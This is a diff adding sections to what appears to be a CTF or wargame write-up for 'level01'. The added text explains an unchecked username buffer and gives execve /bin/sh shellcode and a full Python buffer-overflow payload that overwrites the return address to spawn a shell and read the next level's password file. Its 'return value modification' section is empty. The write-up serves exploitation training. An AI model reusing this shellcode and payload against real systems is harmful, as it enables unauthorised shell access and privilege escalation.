@@ -144,6 +144,30 @@ The password check does not provide any shell or print of the necessary .pass co
 
 Using the vulnerability that the user inputs are not sanatized and we can overflow the buffer, a shellcode injection and return value modification to execute this shell will be the necessary approach.
 
+## shellcode injection
+
+The variable where the user input for the username is written to can be up to 100 bytes.
+The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
+That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the necessary username `dat_wil` infront of it to pass the username verification.
+
+## return value modification
+
+
+
+# Payload
+
+```bash
+(python -c 'import struct, sys, time; \
+target = struct.pack("<I", 0x0804a047); \
+input1 = "dat_wil" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80"; \
+input2 = "B"*80 + target; \
+sys.stdout.write(input1 + "\n"); \
+sys.stdout.flush(); \
+time.sleep(0.5); \
+sys.stdout.write(input2 + "\n"); \
+sys.stdout.flush()'; cat) | ./level01
+```
+
 ```bash
 cat /home/users/level02/.pass
 ```
